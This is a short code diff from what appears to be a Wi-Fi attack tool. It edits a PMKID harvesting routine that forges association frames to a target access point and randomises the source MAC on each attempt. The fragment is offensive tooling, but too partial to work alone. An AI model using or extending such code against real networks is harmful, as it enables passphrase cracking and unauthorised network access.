@@ -178,14 +178,14 @@ class PmkidHarvestAttack(Campaign):
         logger.info("[PMKID] forged Assoc RSN IE (AKM→PSK 0x%02x, mfp_capable=%s): %s",
                     akm, self.target.pmf_capable, self._assoc_rsn_ie.hex())
 
-        lease = self.array.lease(channel=self.target.channel, fake_mac=True, bssid=self.bssid_bytes)
+        lease = self.array.lease(channel=self.target.channel, bssid=self.bssid_bytes)
         async with lease as iface:
             self.source_mac = str_to_mac(lease.active_monitor_mac)
             for attempt in range(1, self.attempts + 1):
                 if self.stopped:
                     return
                 if attempt > 1:
-                    self.source_mac = await lease.rotate_mac()
+                    self.source_mac = await lease.set_random_mac()
                 logger.info(
                     f"[PMKID] Attempt {attempt}/{self.attempts}: Auth + Assoc Req to "
                     f"{self.target.bssid} as {mac_to_str(self.source_mac)}"
